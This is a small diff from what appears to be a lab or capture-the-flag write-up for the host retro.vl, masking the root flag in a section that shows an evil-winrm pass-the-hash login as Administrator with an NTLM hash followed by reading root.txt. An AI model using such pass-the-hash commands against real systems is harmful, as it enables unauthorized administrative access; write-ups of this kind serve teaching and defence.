@@ -152,7 +152,7 @@ Pass-the-hash into a shell and read root:
 ```bash
 evil-winrm -u Administrator -H 252fac7066d93dd009d4fd2cd0368389 -i retro.vl
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat root.txt
-# 40fce9c3f09024bcab29d377ee1ed071
+# 40fce***************************
 ```
 
 ## What a defender should have caught
